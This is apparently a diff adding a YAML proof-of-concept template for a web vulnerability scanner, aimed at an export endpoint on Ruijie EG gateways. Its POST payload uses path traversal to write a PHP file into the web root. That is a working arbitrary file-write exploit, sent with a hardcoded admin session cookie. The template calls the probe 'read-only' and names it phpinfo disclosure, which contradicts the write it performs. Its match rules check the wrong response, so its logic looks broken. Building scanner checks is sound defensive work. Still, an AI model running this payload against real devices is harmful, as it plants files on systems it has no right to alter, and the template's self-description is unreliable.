@@ -1,0 +1,73 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1396
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /vwan_pi/export.php
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      Cookie: LOCAL_LANG_COOKIE=zh; RUIJIEID=bnrul7jabde55u5moo2a4q57a0; helpKey=home_sys;user=admin
+      X-Requested-With: XMLHttpRequest
+    PostData: content=<?php phpinfo();?>&filename=../../html/oo.php
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 锐捷EG易网关export后台任意文件写入
+    Description: |-
+      POST /vwan_pi/export.php HTTP/1.1
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: 锐捷EG易网关export后台任意文件写入
+  en:
+    Name: Ruijie phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: Ruijie
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
